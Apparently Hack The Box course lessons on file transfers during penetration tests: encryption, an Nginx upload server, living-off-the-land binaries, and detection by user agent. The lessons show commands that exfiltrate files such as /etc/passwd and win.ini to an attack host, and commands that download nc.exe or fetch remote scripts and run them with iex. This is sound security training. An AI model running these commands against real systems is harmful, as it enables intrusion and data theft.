+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Text</span>) {<span class="hljs-variable">$cipherBytes</span> = [<span class="hljs-type">System.Convert</span>]::FromBase64String(<span class="hljs-variable">$Text</span>)}
+                
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Path</span>) {
+                    <span class="hljs-variable">$File</span> = <span class="hljs-built_in">Get-Item</span> <span class="hljs-literal">-Path</span> <span class="hljs-variable">$Path</span> <span class="hljs-literal">-ErrorAction</span> SilentlyContinue
+                    <span class="hljs-keyword">if</span> (!<span class="hljs-variable">$File</span>.FullName) {
+                        <span class="hljs-built_in">Write-Error</span> <span class="hljs-literal">-Message</span> <span class="hljs-string">"File not found!"</span>
+                        <span class="hljs-keyword">break</span>
+                    }
+                    <span class="hljs-variable">$cipherBytes</span> = [<span class="hljs-type">System.IO.File</span>]::ReadAllBytes(<span class="hljs-variable">$File</span>.FullName)
+                    <span class="hljs-variable">$outPath</span> = <span class="hljs-variable">$File</span>.FullName <span class="hljs-operator">-replace</span> <span class="hljs-string">".aes"</span>
+                }
+
+                <span class="hljs-variable">$aesManaged</span>.IV = <span class="hljs-variable">$cipherBytes</span>[<span class="hljs-number">0</span><span class="hljs-type">..15</span>]
+                <span class="hljs-variable">$decryptor</span> = <span class="hljs-variable">$aesManaged</span>.CreateDecryptor()
+                <span class="hljs-variable">$decryptedBytes</span> = <span class="hljs-variable">$decryptor</span>.TransformFinalBlock(<span class="hljs-variable">$cipherBytes</span>, <span class="hljs-number">16</span>, <span class="hljs-variable">$cipherBytes</span>.Length - <span class="hljs-number">16</span>)
+                <span class="hljs-variable">$aesManaged</span>.Dispose()
+
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Text</span>) {<span class="hljs-keyword">return</span> [<span class="hljs-type">System.Text.Encoding</span>]::UTF8.GetString(<span class="hljs-variable">$decryptedBytes</span>).Trim([<span class="hljs-built_in">char</span>]<span class="hljs-number">0</span>)}
+                
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Path</span>) {
+                    [<span class="hljs-type">System.IO.File</span>]::WriteAllBytes(<span class="hljs-variable">$outPath</span>, <span class="hljs-variable">$decryptedBytes</span>)
+                    (<span class="hljs-built_in">Get-Item</span> <span class="hljs-variable">$outPath</span>).LastWriteTime = <span class="hljs-variable">$File</span>.LastWriteTime
+                    <span class="hljs-keyword">return</span> <span class="hljs-string">"File decrypted to <span class="hljs-variable">$outPath</span>"</span>
+                }
+            }
+        }
+    }
+
+    <span class="hljs-keyword">End</span> {
+        <span class="hljs-variable">$shaManaged</span>.Dispose()
+        <span class="hljs-variable">$aesManaged</span>.Dispose()
+    }
+}
+</code></pre></div><p>We can use any previously shown file transfer methods to get this file onto a target host. After the script has been transferred, it only needs to be imported as a module, as shown below.</p>
+<h4>Import Module Invoke-AESEncryption.ps1</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Import-Module</span> .\<span class="hljs-built_in">Invoke-AESEncryption</span>.ps1
+</code></pre></div><p>After the script is imported, it can encrypt strings or files, as shown in the following examples. This command creates an encrypted file with the same name as the encrypted file but with the extension "<code>.aes</code>."</p>
+<h4>File Encryption Example</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Invoke-AESEncryption</span> <span class="hljs-literal">-Mode</span> Encrypt <span class="hljs-literal">-Key</span> <span class="hljs-string">"p4ssw0rd"</span> <span class="hljs-literal">-Path</span> .\scan<span class="hljs-literal">-results</span>.txt
+
+File encrypted to C:\htb\scan<span class="hljs-literal">-results</span>.txt.aes
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">ls</span>
+
+    Directory: C:\htb
+
+Mode                 LastWriteTime         Length Name
+<span class="hljs-literal">----</span>                 <span class="hljs-literal">-------------</span>         <span class="hljs-literal">------</span> <span class="hljs-literal">----</span>
+<span class="hljs-literal">-a----</span>        <span class="hljs-number">11</span>/<span class="hljs-number">18</span>/<span class="hljs-number">2020</span>  <span class="hljs-number">12</span>:<span class="hljs-number">17</span> AM           <span class="hljs-number">9734</span> <span class="hljs-built_in">Invoke-AESEncryption</span>.ps1
+<span class="hljs-literal">-a----</span>        <span class="hljs-number">11</span>/<span class="hljs-number">18</span>/<span class="hljs-number">2020</span>  <span class="hljs-number">12</span>:<span class="hljs-number">19</span> PM           <span class="hljs-number">1724</span> scan<span class="hljs-literal">-results</span>.txt
+<span class="hljs-literal">-a----</span>        <span class="hljs-number">11</span>/<span class="hljs-number">18</span>/<span class="hljs-number">2020</span>  <span class="hljs-number">12</span>:<span class="hljs-number">20</span> PM           <span class="hljs-number">3448</span> scan<span class="hljs-literal">-results</span>.txt.aes
+</code></pre></div><p>Using very <code>strong</code> and <code>unique</code> passwords for encryption for every company where a penetration test is performed is essential. This is to prevent sensitive files and information from being decrypted using one single password that may have been leaked and cracked by a third party.</p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">File Encryption on Linux</h2>
+<p><a href="https://www.openssl.org/" target="_blank" rel="noopener noreferrer">OpenSSL</a> is frequently included in Linux distributions, with sysadmins using it to generate security certificates, among other tasks. OpenSSL can be used to send files "nc style" to encrypt files.</p>
+<p>To encrypt a file using <code>openssl</code> we can select different ciphers, see <a href="https://www.openssl.org/docs/man1.1.1/man1/openssl-enc.html" target="_blank" rel="noopener noreferrer">OpenSSL man page</a>. Let's use <code>-aes256</code> as an example. We can also override the default iterations counts with the option <code>-iter 100000</code> and add the option <code>-pbkdf2</code> to use the Password-Based Key Derivation Function 2 algorithm. When we hit enter, we'll need to provide a password.</p>
+<h4>Encrypting /etc/passwd with openssl</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl enc -aes256 -iter 100000 -pbkdf2 -in /etc/passwd -out passwd.enc
+
+enter aes-256-cbc encryption password:                                                         
+Verifying - enter aes-256-cbc encryption password:                              
+</code></pre></div><p>Remember to use a strong and unique password to avoid brute-force cracking attacks should an unauthorized party obtain the file. To decrypt the file, we can use the following command:</p>
+<h4>Decrypt passwd.enc with openssl</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl enc -d -aes256 -iter 100000 -pbkdf2 -in passwd.enc -out passwd                    
+
+enter aes-256-cbc decryption password:
+</code></pre></div><p>We can use any of the previous methods to transfer this file, but it's recommended to use a secure transport method such as HTTPS, SFTP, or SSH. As always, practice the examples in this section against target hosts in this or other modules and reproduce what you can (such as the <code>openssl</code> examples using the Pwnbox. The following section will cover different ways to transfer files over HTTP and HTTPS.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Catching Files over HTTP/S<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-6-h2-1" class="anchored">HTTP/S</h2>
+<p>Web transfer is the most common way most people transfer files because <code>HTTP</code>/<code>HTTPS</code> are the most common protocols allowed through firewalls. Another immense benefit is that, in many cases, the file will be encrypted in transit. There is nothing worse than being on a penetration test, and a client's network IDS picks up on a sensitive file being transferred over plaintext and having them ask why we sent a password to our cloud server without using encryption.</p>
+<p>We have already discussed using the Python3 <a href="https://github.com/Densaugeo/uploadserver" target="_blank" rel="noopener noreferrer">uploadserver module</a> to set up a web server with upload capabilities, but we can also use Apache or Nginx. This section will cover creating a secure web server for file upload operations.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Nginx - Enabling PUT</h2>
+<p>A good alternative for transferring files to <code>Apache</code> is <a href="https://www.nginx.com/resources/wiki/" target="_blank" rel="noopener noreferrer">Nginx</a> because the configuration is less complicated, and the module system does not lead to security issues as <code>Apache</code> can.</p>
+<p>When allowing <code>HTTP</code> uploads, it is critical to be 100% positive that users cannot upload web shells and execute them. <code>Apache</code> makes it easy to shoot ourselves in the foot with this, as the <code>PHP</code> module loves to execute anything ending in <code>PHP</code>. Configuring <code>Nginx</code> to use PHP is nowhere near as simple.</p>
+<h4>Create a Directory to Handle Uploaded Files</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo mkdir -p /var/www/uploads/SecretUploadDirectory
+</code></pre></div><h4>Change the Owner to www-data</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo chown -R www-data:www-data /var/www/uploads/SecretUploadDirectory
+</code></pre></div><h4>Create Nginx Configuration File</h4>
+<p>Create the Nginx configuration file by creating the file <code>/etc/nginx/sites-available/upload.conf</code> with the contents:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">server {
+    listen 9001;
+    
+    location /SecretUploadDirectory/ {
+        root    /var/www/uploads;
+        dav_methods PUT;
+    }
+}
+</code></pre></div><h4>Symlink our Site to the sites-enabled Directory</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">
+sudo ln -s /etc/nginx/sites-available/upload.conf /etc/nginx/sites-enabled/
+</code></pre></div><h4>Start Nginx</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo systemctl restart nginx.service
+</code></pre></div><p>If we get any error messages, check <code>/var/log/nginx/error.log</code>. If using Pwnbox, we will see port 80 is already in use.</p>
+<h4>Verifying Errors</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tail -2 /var/log/nginx/error.log
+
+2020/11/17 16:11:56 [emerg] 5679#5679: bind() to 0.0.0.0:`80` failed (98: A`ddress already in use`)
+2020/11/17 16:11:56 [emerg] 5679#5679: still could not bind()
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ss -lnpt | grep 80
+
+LISTEN 0      100          0.0.0.0:80        0.0.0.0:*    users:(("python",pid=`2811`,fd=3),("python",pid=2070,fd=3),("python",pid=1968,fd=3),("python",pid=1856,fd=3))
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ps -ef | grep 2811
+
+user65      2811    1856  0 16:05 ?        00:00:04 `python -m websockify 80 localhost:5901 -D`
+root        6720    2226  0 16:14 pts/0    00:00:00 grep --color=auto 2811
+</code></pre></div><p>We see there is already a module listening on port 80. To get around this, we can remove the default Nginx configuration, which binds on port 80.</p>
+<h4>Remove NginxDefault Configuration</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo rm /etc/nginx/sites-enabled/default
+</code></pre></div><p>Now we can test uploading by using <code>cURL</code> to send a <code>PUT</code> request. In the below example, we will upload the <code>/etc/passwd</code> file to the server and call it users.txt</p>
+<h4>Upload File Using cURL</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -T /etc/passwd http://localhost:9001/SecretUploadDirectory/users.txt
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo tail -1 /var/www/uploads/SecretUploadDirectory/users.txt 
+
+user65:x:1000:1000:,,,:/home/user65:/bin/bash
+</code></pre></div><p>Once we have this working, a good test is to ensure the directory listing is not enabled by navigating to <code>http://localhost/SecretUploadDirectory</code>. By default, with <code>Apache</code>, if we hit a directory without an index file (index.html), it will list all the files. This is bad for our use case of exfilling files because most files are sensitive by nature, and we want to do our best to hide them. Thanks to <code>Nginx</code> being minimal, features like that are not enabled by default.</p>
+<hr>
+<h2 id="section-6-h2-3" class="anchored">Using Built-in Tools</h2>
+<p>In the next section, we'll introduce the topic of "Living off the Land" or using built-in Windows and Linux utilities to perform file transfer activities. We will repeatedly come back to this concept throughout the modules in the Penetration Tester path when covering tasks such as Windows and Linux privilege escalation and Active Directory enumeration and exploitation.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Living off The Land<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>The phrase "Living off the land" was coined by Christopher Campbell <a href="https://twitter.com/obscuresec" target="_blank" rel="noopener noreferrer">@obscuresec</a> &amp; Matt Graeber <a href="https://twitter.com/mattifestation" target="_blank" rel="noopener noreferrer">@mattifestation</a> at <a href="https://www.youtube.com/watch?v=j-r6UonEkUw" target="_blank" rel="noopener noreferrer">DerbyCon 3</a>.</p>
+<p>The term LOLBins (Living off the Land binaries) came from a Twitter discussion on what to call binaries that an attacker can use to perform actions beyond their original purpose. There are currently two websites that aggregate information on Living off the Land binaries:</p>
+<ul>
+<li><a href="https://lolbas-project.github.io" target="_blank" rel="noopener noreferrer">LOLBAS Project for Windows Binaries</a></li>
+<li><a href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">GTFOBins for Linux Binaries</a></li>
+</ul>
+<p>Living off the Land binaries can be used to perform functions such as:</p>
+<ul>
+<li>Download</li>
+<li>Upload</li>
+<li>Command Execution</li>
+<li>File Read</li>
+<li>File Write</li>
+<li>Bypasses</li>
+</ul>
+<p>This section will focus on using LOLBAS and GTFOBins projects and provide examples for download and upload functions on Windows &amp; Linux systems.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">Using the LOLBAS and GTFOBins Project</h2>
+<p><a href="https://lolbas-project.github.io/#" target="_blank" rel="noopener noreferrer">LOLBAS for Windows</a> and <a href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">GTFOBins for Linux</a> are websites where we can search for binaries we can use for different functions.</p>
+<h3 id="section-7-h3-1" class="anchored">LOLBAS</h3>
+<p>To search for download and upload functions in <a href="https://lolbas-project.github.io/" target="_blank" rel="noopener noreferrer">LOLBAS</a> we can use <code>/download</code> or <code>/upload</code>.</p>
+<p><img class="md-image" src="../../assets/media/a7/a72fc8b104818daf.webp" alt="LOLBAS project page listing binaries like CertReq.exe with functions and ATT&amp;CK techniques." width="892" height="539" loading="lazy" decoding="async" data-full="../../assets/media/a7/a72fc8b104818daf.webp" data-caption="LOLBAS project page listing binaries like CertReq.exe with functions and ATT&amp;CK techniques."></p>
+<p>Let's use <a href="https://lolbas-project.github.io/lolbas/Binaries/Certreq/" target="_blank" rel="noopener noreferrer">CertReq.exe</a> as an example.</p>
+<p>We need to listen on a port on our attack host for incoming traffic using Netcat and then execute certreq.exe to upload a file.</p>
+<h4>Upload win.ini to our Pwnbox</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; certreq.exe -Post -config http://192.168.49.128:8000/ c:\windows\win.ini
+Certificate Request Processor: The operation timed out 0x80072ee2 (WinHttp: 12002 ERROR_WINHTTP_TIMEOUT)
+</code></pre></div><p>This will send the file to our Netcat session, and we can copy-paste its contents.</p>
+<h4>File Received in our Netcat Session</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo nc -lvnp 8000
+
+listening on [any] 8000 ...
+connect to [192.168.49.128] from (UNKNOWN) [192.168.49.1] 53819
+POST / HTTP/1.1
+Cache-Control: no-cache
+Connection: Keep-Alive
+Pragma: no-cache
+Content-Type: application/json
+User-Agent: Mozilla/4.0 (compatible; Win32; NDES client 10.0.19041.1466/vb_release_svc_prod1)
+Content-Length: 92
+Host: 192.168.49.128:8000
+
+; for 16-bit app support
+[fonts]
+[extensions]
+[mci extensions]
+[files]
+[Mail]
+MAPI=1
+</code></pre></div><p>If you get an error when running <code>certreq.exe</code>, the version you are using may not contain the <code>-Post</code> parameter. You can download an updated version <a href="https://github.com/juliourena/plaintext/raw/master/hackthebox/certreq.exe" target="_blank" rel="noopener noreferrer">here</a> and try again.</p>
+<h3 id="section-7-h3-2" class="anchored">GTFOBins</h3>
+<p>To search for the download and upload function in <a href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">GTFOBins for Linux Binaries</a>, we can use <code>+file download</code> or <code>+file upload</code>.</p>
+<p><img class="md-image" src="../../assets/media/3a/3a54553f17807d76.webp" alt="GTFObins page listing Unix binaries with functions like file upload and download, and associated ATT&amp;CK techniques." width="938" height="823" loading="lazy" decoding="async" data-full="../../assets/media/3a/3a54553f17807d76.webp" data-caption="GTFObins page listing Unix binaries with functions like file upload and download, and associated ATT&amp;CK techniques."></p>
+<p>Let's use <a href="https://www.openssl.org/" target="_blank" rel="noopener noreferrer">OpenSSL</a>. It's frequently installed and often included in other software distributions, with sysadmins using it to generate security certificates, among other tasks. OpenSSL can be used to send files "nc style."</p>
+<p>We need to create a certificate and start a server in our Pwnbox.</p>
+<h4>Create Certificate in our Pwnbox</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl req -newkey rsa:2048 -nodes -keyout key.pem -x509 -days 365 -out certificate.pem
+
+Generating a RSA private key
+.......................................................................................................+++++
+................+++++
+writing new private key to 'key.pem'
+-----
+You are about to be asked to enter information that will be incorporated
+into your certificate request.
+What you are about to enter is what is called a Distinguished Name or a DN.
+There are quite a few fields but you can leave some blank
+For some fields there will be a default value,
+If you enter '.', the field will be left blank.
+-----
+Country Name (2 letter code) [AU]:
+State or Province Name (full name) [Some-State]:
+Locality Name (eg, city) []:
+Organization Name (eg, company) [Internet Widgits Pty Ltd]:
+Organizational Unit Name (eg, section) []:
+Common Name (e.g. server FQDN or YOUR name) []:
+Email Address []:
+</code></pre></div><h4>Stand up the Server in our Pwnbox</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl s_server -quiet -accept 80 -cert certificate.pem -key key.pem &lt; /tmp/LinEnum.sh
+</code></pre></div><p>Next, with the server running, we need to download the file from the compromised machine.</p>
+<h4>Download File from the Compromised Machine</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl s_client -connect 10.10.10.32:80 -quiet &gt; LinEnum.sh
+</code></pre></div><hr>
+<h2 id="section-7-h2-2" class="anchored">Other Common Living off the Land tools</h2>
+<h3 id="section-7-h3-3" class="anchored">Bitsadmin Download function</h3>
+<p>The <a href="https://docs.microsoft.com/en-us/windows/win32/bits/background-intelligent-transfer-service-portal" target="_blank" rel="noopener noreferrer">Background Intelligent Transfer Service (BITS)</a> can be used to download files from HTTP sites and SMB shares. It "intelligently" checks host and network utilization into account to minimize the impact on a user's foreground work.</p>
+<h4>File Download with Bitsadmin</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; bitsadmin /transfer wcb /priority foreground http://<span class="hljs-number">10.10</span>.<span class="hljs-number">15.66</span>:<span class="hljs-number">8000</span>/nc.exe C:\Users\htb<span class="hljs-literal">-student</span>\Desktop\nc.exe
+</code></pre></div><p>PowerShell also enables interaction with BITS, enables file downloads and uploads, supports credentials, and can use specified proxy servers.</p>
+<h4>Download</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Import-Module</span> bitstransfer; <span class="hljs-built_in">Start-BitsTransfer</span> <span class="hljs-literal">-Source</span> <span class="hljs-string">"http://10.10.10.32:8000/nc.exe"</span> <span class="hljs-literal">-Destination</span> <span class="hljs-string">"C:\Windows\Temp\nc.exe"</span>
+</code></pre></div><hr>
+<h3 id="section-7-h3-4" class="anchored">Certutil</h3>
+<p>Casey Smith (<a href="https://twitter.com/subtee?lang=en" target="_blank" rel="noopener noreferrer">@subTee</a>) found that Certutil can be used to download arbitrary files. It is available in all Windows versions and has been a popular file transfer technique, serving as a defacto <code>wget</code> for Windows. However, the Antimalware Scan Interface (AMSI) currently detects this as malicious Certutil usage.</p>
+<h4>Download a File with Certutil</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; certutil.exe -verifyctl -split -f http://10.10.10.32:8000/nc.exe
+</code></pre></div><hr>
+<h2 id="section-7-h2-3" class="anchored">Extra Practice</h2>
+<p>It's worth perusing the LOLBAS  and GTFOBins websites and experimenting with as many file transfer methods as possible. The more obscure, the better. You never know when you'll need one of these binaries during an assessment, and it'll save time if you already have detailed notes on multiple options. Some of the binaries that can be leveraged for file transfers may surprise you.</p>
+<p>In the final two sections, we'll touch upon detection considerations regarding file transfers and some steps we can step to evade detection if the scope of our assessment calls for evasive testing.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Detection<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Command-line detection based on blacklisting is straightforward to bypass, even using simple case obfuscation. However, although the process of whitelisting all command lines in a particular environment is initially time-consuming, it is very robust and allows for quick detection and alerting on any unusual command lines.</p>
+<p>Most client-server protocols require the client and server to negotiate how content will be delivered before exchanging information. This is common with the <code>HTTP</code> protocol. There is a need for interoperability amongst different web servers and web browser types to ensure that users have the same experience no matter their browser. HTTP clients are most readily recognized by their user agent string, which the server uses to identify which <code>HTTP</code> client is connecting to it, for example, Firefox, Chrome, etc.</p>
+<p>User agents are not only used to identify web browsers, but anything acting as an <code>HTTP</code> client and connecting to a web server via <code>HTTP</code> can have a user agent string (i.e., <code>cURL</code>, a custom <code>Python</code> script, or common tools such as <code>sqlmap</code>, or <code>Nmap</code>).</p>
+<p>Organizations can take some steps to identify potential user agent strings by first building a list of known legitimate user agent strings, user agents used by default operating system processes, common user agents used by update services such as Windows Update, and antivirus updates, etc. These can be fed into a SIEM tool used for threat hunting to filter out legitimate traffic and focus on anomalies that may indicate suspicious behavior. Any suspicious-looking user agent strings can then be further investigated to determine whether they were used to perform malicious actions. This <a href="http://useragentstring.com/index.php" target="_blank" rel="noopener noreferrer">website</a> is handy for identifying common user agent strings. A list of user agent strings is available <a href="http://useragentstring.com/pages/useragentstring.php" target="_blank" rel="noopener noreferrer">here</a>.</p>
+<p>Malicious file transfers can also be detected by their user agents. The following user agents/headers were observed from common <code>HTTP</code> transfer techniques (tested on Windows 10, version 10.0.14393, with PowerShell 5).</p>
+<h4>Invoke-WebRequest - Client</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Invoke-WebRequest</span> http://<span class="hljs-number">10.10</span>.<span class="hljs-number">10.32</span>/nc.exe <span class="hljs-literal">-OutFile</span> <span class="hljs-string">"C:\Users\Public\nc.exe"</span> 
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Invoke-RestMethod</span> http://<span class="hljs-number">10.10</span>.<span class="hljs-number">10.32</span>/nc.exe <span class="hljs-literal">-OutFile</span> <span class="hljs-string">"C:\Users\Public\nc.exe"</span>
+</code></pre></div><h4>Invoke-WebRequest - Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">GET /nc.exe HTTP/1.1
+User-Agent: Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.14393.0
+</code></pre></div><h4>WinHttpRequest - Client</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$h</span>=<span class="hljs-built_in">new-object</span> <span class="hljs-literal">-com</span> WinHttp.WinHttpRequest.<span class="hljs-number">5.1</span>;
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$h</span>.open(<span class="hljs-string">'GET'</span>,<span class="hljs-string">'http://10.10.10.32/nc.exe'</span>,<span class="hljs-variable">$false</span>);
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$h</span>.send();
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">iex</span> <span class="hljs-variable">$h</span>.ResponseText
+</code></pre></div><h4>WinHttpRequest - Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">GET /nc.exe HTTP/1.1
+Connection: Keep-Alive
+Accept: */*
+User-Agent: Mozilla/4.0 (compatible; Win32; WinHttp.WinHttpRequest.5)
+</code></pre></div><h4>Msxml2 - Client</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$h</span>=<span class="hljs-built_in">New-Object</span> <span class="hljs-literal">-ComObject</span> Msxml2.XMLHTTP;
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$h</span>.open(<span class="hljs-string">'GET'</span>,<span class="hljs-string">'http://10.10.10.32/nc.exe'</span>,<span class="hljs-variable">$false</span>);
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$h</span>.send();
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">iex</span> <span class="hljs-variable">$h</span>.responseText
+</code></pre></div><h4>Msxml2 - Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">GET /nc.exe HTTP/1.1
+Accept: */*
+Accept-Language: en-us
+UA-CPU: AMD64
+Accept-Encoding: gzip, deflate
+User-Agent: Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 10.0; Win64; x64; Trident/7.0; .NET4.0C; .NET4.0E)
+</code></pre></div><h4>Certutil - Client</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; certutil -urlcache -split -f http://10.10.10.32/nc.exe 
+C:\htb&gt; certutil -verifyctl -split -f http://10.10.10.32/nc.exe
+</code></pre></div><h4>Certutil - Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">GET /nc.exe HTTP/1.1
+Cache-Control: no-cache
+Connection: Keep-Alive
+Pragma: no-cache
+Accept: */*
+User-Agent: Microsoft-CryptoAPI/10.0
+</code></pre></div><h4>BITS - Client</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Import-Module</span> bitstransfer;
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Start-BitsTransfer</span> <span class="hljs-string">'http://10.10.10.32/nc.exe'</span> <span class="hljs-variable">$env:temp</span>\t;
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$r</span>=<span class="hljs-built_in">gc</span> <span class="hljs-variable">$env:temp</span>\t;
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">rm</span> <span class="hljs-variable">$env:temp</span>\t; 
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">iex</span> <span class="hljs-variable">$r</span>
+</code></pre></div><h4>BITS - Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">HEAD /nc.exe HTTP/1.1
+Connection: Keep-Alive
+Accept: */*
+Accept-Encoding: identity
+User-Agent: Microsoft BITS/7.8
